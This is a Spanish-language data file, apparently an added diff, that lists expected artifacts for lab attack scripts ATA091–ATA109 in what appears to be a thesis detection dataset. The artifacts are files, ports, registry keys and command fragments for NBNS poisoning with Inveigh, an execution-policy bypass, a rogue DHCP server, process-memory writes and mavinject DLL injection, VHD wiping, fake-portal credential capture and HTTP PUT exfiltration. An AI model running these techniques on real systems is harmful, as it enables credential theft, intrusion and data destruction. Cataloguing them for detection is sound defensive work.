+ATA091_ataque.ps1,texto_de_guion,Invoke-Inveigh -ConsoleOutput N -LogOutput Y,no,Invoke-Inveigh envenena NBNS/mDNS para capturar hashes
+ATA091_ataque.ps1,texto_de_guion,Set-ExecutionPolicy -Scope Process -ExecutionPolicy Bypass,no,elude la politica de ejecucion para cargar Inveigh
+ATA091_ataque.ps1,fichero,C:\lab-attack\ATA091\Inveigh.ps1,si,herramienta Inveigh cargada con dot-sourcing
+ATA091_ataque.ps1,linea_de_comandos,tfg-fake,no,cmd.exe /c dir \\tfg-fake\share provoca la resolucion de nombre que Inveigh envenena
+ATA091_ataque.ps1,red,137 udp,no,Inveigh escucha NBNS en UDP 137
+ATA091_ataque.ps1,red,5353 udp,no,Inveigh escucha mDNS en UDP 5353
+ATA091_ataque.ps1,fichero,C:\lab-attack\ATA091\evidencias\Inveigh-*,si,Inveigh escribe aqui sus registros de captura
+ATA092_ataque.ps1,red,127.0.0.1:67 udp,no,servidor DHCP falso en UDP 67 que contesta DHCPOFFER/DHCPACK
+ATA092_ataque.ps1,texto_de_guion,DHCPDISCOVER xid=,no,mensaje DHCPDISCOVER del cliente
+ATA092_ataque.ps1,texto_de_guion,DHCPOFFER ip=,no,oferta DHCP falsa con gateway y DNS del atacante
+ATA092_ataque.ps1,texto_de_guion,System.Net.Sockets.UdpClient,no,UdpClient para el servidor DHCP falso y el cliente
+ATA092_ataque.ps1,fichero,C:\lab-attack\ATA092\evidencias\lease.txt,si,Out-File guarda la oferta y el ack del lease falso
+ATA093_ataque.ps1,texto_de_guion,[System.IO.Compression.ZipFile]::CreateFromDirectory(,no,crea el archivo zip de la carpeta de datos
+ATA093_ataque.ps1,fichero,C:\lab-attack\ATA093\archivo.zip,si,CreateFromDirectory crea el archivo
+ATA093_ataque.ps1,fichero,C:\lab-attack\ATA093\datos\doc_*.txt,si,20 ficheros creados y leidos al archivarlos
+ATA093_ataque.ps1,fichero,C:\lab-attack\ATA093\extraido\*,si,ExtractToDirectory extrae el archivo para verificarlo
+ATA094_ataque.ps1,texto_de_guion,System.IO.BinaryWriter,no,escribe un formato de archivo propio (sin utilidad estandar)
+ATA094_ataque.ps1,texto_de_guion,GetBytes('TFGARCH1'),no,cabecera magica del formato propio
+ATA094_ataque.ps1,fichero,C:\lab-attack\ATA094\custom.tfg,si,WriteAllBytes crea el archivo propio ofuscado con XOR
+ATA094_ataque.ps1,fichero,C:\lab-attack\ATA094\datos\doc_*.txt,si,20 ficheros creados y leidos para archivarlos
+ATA094_ataque.ps1,fichero,C:\lab-attack\ATA094\extraido\*,si,la decodificacion escribe aqui los ficheros reconstruidos
+ATA095_ataque.ps1,fichero,C:\lab-attack\ATA095\libro.csv,si,"libro creado, leido con Import-Csv y sobrescrito con Export-Csv"
+ATA095_ataque.ps1,texto_de_guion,Export-Csv -Path,no,$rows | Export-Csv -Path $libro sobrescribe el fichero manipulado
+ATA095_ataque.ps1,texto_de_guion,-NoTypeInformation,no,opcion de la reescritura del CSV
+ATA096_ataque.ps1,red,127.0.0.1:9095 tcp,no,Invoke-WebRequest usa un proxy local TcpListener que reescribe el cuerpo
+ATA096_ataque.ps1,red,192.168.65.1:9090 tcp,no,el proxy reenvia el cuerpo manipulado al receptor con TcpClient.Connect
+ATA096_ataque.ps1,texto_de_guion,MANIPULADO-POR-PROXY,no,cadena que el proxy anade al cuerpo en transito
+ATA096_ataque.ps1,texto_de_guion,-Proxy 'http://127.0.0.1:9095',no,Invoke-WebRequest enruta la peticion por el proxy local
+ATA096_ataque.ps1,texto_de_guion,System.Net.Sockets.TcpListener,no,proxy local en un Start-Job que escucha en 9095
+ATA096_ataque.ps1,fichero,C:\lab-attack\ATA096\evidencias\proxy.log,si,el proxy anota los hashes original y modificado
+ATA096_ataque.ps1,fichero,C:\lab-attack\ATA096\payload.txt,si,payload creado que se envia a traves del proxy
+ATA097_ataque.ps1,linea_de_comandos,ATA097_toy.ps1,no,Start-Process powershell.exe -File ATA097_toy.ps1 lanza el proceso cuya memoria se edita
+ATA097_ataque.ps1,texto_de_guion,WriteProcessMemory(IntPtr h,no,P/Invoke de WriteProcessMemory para escribir en otro proceso
+ATA097_ataque.ps1,texto_de_guion,OpenProcess(int access,no,P/Invoke de OpenProcess para abrir el proceso victima
+ATA097_ataque.ps1,texto_de_guion,TFG-MANIPULATED-STRING,no,valor escrito en la memoria del otro proceso
+ATA097_ataque.ps1,texto_de_guion,"DllImport(""kernel32.dll"", SetLastError=true)",no,importaciones de kernel32 para manipular memoria ajena
+ATA097_ataque.ps1,fichero,C:\lab-attack\ATA097\evidencias\toy_addr.txt,si,el proceso toy publica la direccion de su dato
+ATA097_ataque.ps1,fichero,C:\lab-attack\ATA097\evidencias\toy_out.txt,si,"el proceso toy registra el valor de su memoria, que cambia tras la edicion"
+ATA098_ataque.ps1,fichero,C:\lab-attack\ATA098\labdisk100.vhd,si,Set-VhdPattern sobrescribe los 100 MiB del VHD con 0xAA y luego 0xFF
+ATA098_ataque.ps1,texto_de_guion,function Set-VhdPattern,no,funcion que rellena todo el disco virtual con un patron
+ATA098_ataque.ps1,texto_de_guion,[IO.FileAccess]::ReadWrite,no,abre el VHD en lectura-escritura para sobrescribirlo
+ATA098_ataque.ps1,texto_de_guion,-eq 'conectix',no,comprueba el pie del VHD tras el borrado
+ATA099_ataque.ps1,fichero,C:\lab-attack\ATA099\labdisk100.vhd,si,Set-VhdPattern y Clear-VhdRange sobrescriben el VHD y lo ponen a ceros
+ATA099_ataque.ps1,texto_de_guion,function Clear-VhdRange,no,funcion que pone a cero un rango del disco virtual
+ATA099_ataque.ps1,texto_de_guion,[IO.FileAccess]::ReadWrite,no,abre el VHD en lectura-escritura para borrarlo
+ATA099_ataque.ps1,texto_de_guion,-eq 'conectix',no,comprueba el pie del VHD tras el borrado
+ATA100_ataque.ps1,fichero,C:\lab-attack\ATA100\labdisk100.vhd,si,"se borran la primera MiB y el pie del VHD, destruyendo su estructura"
+ATA100_ataque.ps1,texto_de_guion,function Clear-VhdRange,no,funcion que pone a cero rangos del disco virtual
+ATA100_ataque.ps1,texto_de_guion,"Seek(510, [IO.SeekOrigin]::Begin)",no,escribe la firma MBR 0x55AA antes de destruir la estructura
+ATA100_ataque.ps1,texto_de_guion,Mount-DiskImage -ImagePath,no,intenta montar el VHD tras destruirlo
+ATA101_ataque.ps1,texto_de_guion,Mount-DiskImage -ImagePath,no,monta el VHD como medio extraible
+ATA101_ataque.ps1,texto_de_guion,Initialize-Disk -Number,no,inicializa el disco montado
+ATA101_ataque.ps1,texto_de_guion,Format-Volume -DriveLetter,no,formatea el volumen NTFS del VHD
+ATA101_ataque.ps1,texto_de_guion,-NewFileSystemLabel 'TFGLAB',no,etiqueta del volumen creado
+ATA101_ataque.ps1,fichero,C:\lab-attack\ATA101\labdisk100.vhd,si,VHD montado y escrito como medio extraible
+ATA101_ataque.ps1,fichero,C:\lab-attack\ATA101\copiados\*,si,Copy-Item recolecta aqui los 20 documentos del medio
+ATA102_ataque.ps1,texto_de_guion,Mount-DiskImage -ImagePath,no,monta el VHD para escribir en el medio extraible
+ATA102_ataque.ps1,texto_de_guion,Format-Volume -DriveLetter,no,formatea el volumen NTFS del VHD
+ATA102_ataque.ps1,texto_de_guion,Dismount-DiskImage -ImagePath,no,desmonta el VHD tras copiar
+ATA102_ataque.ps1,fichero,C:\lab-attack\ATA102\labdisk100.vhd,si,VHD montado y escrito con los datos exfiltrados
+ATA102_ataque.ps1,fichero,C:\lab-attack\ATA102\botin\loot_*.txt,si,20 ficheros de botin creados y copiados al medio
+ATA103_ataque.ps1,servicio_o_tarea,labshare,no,New-SmbShare crea el recurso compartido y Remove-SmbShare lo elimina
+ATA103_ataque.ps1,registro,HKLM\SYSTEM\CurrentControlSet\Services\LanmanServer\Shares,no,New-SmbShare registra el recurso labshare en la clave Shares
+ATA103_ataque.ps1,texto_de_guion,New-SmbShare -Name,no,New-SmbShare -Name $smb -Path $shareDir crea el recurso compartido
+ATA103_ataque.ps1,texto_de_guion,Remove-SmbShare -Name,no,elimina el recurso compartido tras copiar
+ATA103_ataque.ps1,red,127.0.0.1:445 tcp,no,Copy-Item sobre la ruta UNC \\127.0.0.1\labshare usa SMB
+ATA103_ataque.ps1,fichero,C:\lab-attack\ATA103\share\doc_*.txt,si,20 ficheros creados en la carpeta compartida y leidos por SMB
+ATA103_ataque.ps1,fichero,C:\lab-attack\ATA103\copiados\*,si,Copy-Item recolecta aqui los ficheros del recurso compartido
+ATA104_ataque.ps1,texto_de_guion,[System.Windows.Forms.SendKeys]::SendWait('TFG-GUI-TEXT'),no,inyecta teclas en el formulario cuyo contenido se captura
+ATA104_ataque.ps1,texto_de_guion,CopyFromScreen,no,Graphics.CopyFromScreen captura la pantalla con el formulario
+ATA104_ataque.ps1,texto_de_guion,New-Object System.Windows.Forms.Form,no,crea la ventana de la que se captura la entrada
+ATA104_ataque.ps1,fichero,C:\lab-attack\ATA104\captura.png,si,Bitmap.Save escribe la captura de pantalla
+ATA105_ataque.ps1,red,127.0.0.1:8081 tcp,no,Invoke-WebRequest POST de credenciales al portal falso local
+ATA105_ataque.ps1,texto_de_guion,System.Net.HttpListener,no,el portal falso es un HttpListener en un Start-Job
+ATA105_ataque.ps1,texto_de_guion,username=tfg_user&password=TFG-DUMMY-PASS,no,credenciales enviadas y capturadas por el portal
+ATA105_ataque.ps1,texto_de_guion,Invoke-WebRequest -Uri,no,Invoke-WebRequest -Uri ... -Method POST envia las credenciales
+ATA105_ataque.ps1,fichero,C:\lab-attack\ATA105\creds.txt,si,el portal guarda aqui el cuerpo con las credenciales capturadas
+ATA106_ataque.ps1,proceso,mavinject.exe,no,mavinject.exe /INJECTRUNNING inyecta una DLL en un proceso en ejecucion
+ATA106_ataque.ps1,linea_de_comandos,/INJECTRUNNING,no,& $mav $toyProc.Id /INJECTRUNNING $dll
+ATA106_ataque.ps1,fichero,C:\lab-attack\ATA106\T1056.004x64.dll,si,DLL de hooking inyectada en el proceso toy
+ATA106_ataque.ps1,linea_de_comandos,ATA106_toy.ps1,no,Start-Process powershell.exe -File ATA106_toy.ps1 lanza el proceso victima del hook
+ATA106_ataque.ps1,red,127.0.0.1:8443 tcp,no,el proceso toy hace HTTPS local cuyo cifrado se intercepta con el hook
+ATA106_ataque.ps1,fichero,C:\lab-attack\ATA106\hook.log,si,salida del proceso hookeado con el log de captura
+ATA106_ataque.ps1,fichero,C:\lab-attack\ATA106\ATA106_toy.ps1,si,Set-Content crea el guion victima que se lanza
+ATA106_ataque.ps1,texto_de_guion,New-SelfSignedCertificate -DnsName,no,certificado autofirmado para el servidor TLS local
+ATA107_ataque.ps1,red,192.168.65.1:9092 tcp,no,20 PUT HTTP al staging remoto
+ATA107_ataque.ps1,texto_de_guion,Invoke-WebRequest -Uri,no,Invoke-WebRequest -Uri ... -Method PUT -InFile sube cada fichero
+ATA107_ataque.ps1,texto_de_guion,-Method PUT -InFile,no,parametros de subida de fichero con PUT
+ATA107_ataque.ps1,fichero,C:\lab-attack\ATA107\staging_local\stage_*.txt,si,20 ficheros creados y leidos para subirlos al staging remoto
+ATA108_ataque.ps1,fichero,C:\lab-attack\ATA108\fuentes\doc_*.docx,si,20 documentos creados y recolectados
+ATA108_ataque.ps1,fichero,C:\lab-attack\ATA108\staging\*,si,Copy-Item reune aqui los documentos recolectados
+ATA108_ataque.ps1,texto_de_guion,-File -Recurse,no,Get-ChildItem -File -Recurse enumera los documentos a recolectar
+ATA108_ataque.ps1,texto_de_guion,doc_{0:D2}.docx,no,nombre de los documentos de oficina recolectados
+ATA109_ataque.ps1,fichero,C:\lab-attack\ATA109\perfil\regla_reenvio.json,si,Set-Content crea la regla de reenvio de correo
+ATA109_ataque.ps1,fichero,C:\lab-attack\ATA109\sink\mensaje.eml,si,Copy-Item reenvia el mensaje al buzon sumidero
+ATA109_ataque.ps1,fichero,C:\lab-attack\ATA109\perfil\inbox\mensaje.eml,si,mensaje original creado y copiado
+ATA109_ataque.ps1,texto_de_guion,"""nombre"": ""TFG-Forward""",no,regla de reenvio en JSON escrita con Set-Content
+ATA109_ataque.ps1,texto_de_guion,sink@tfg.local,no,direccion de destino de la regla de reenvio
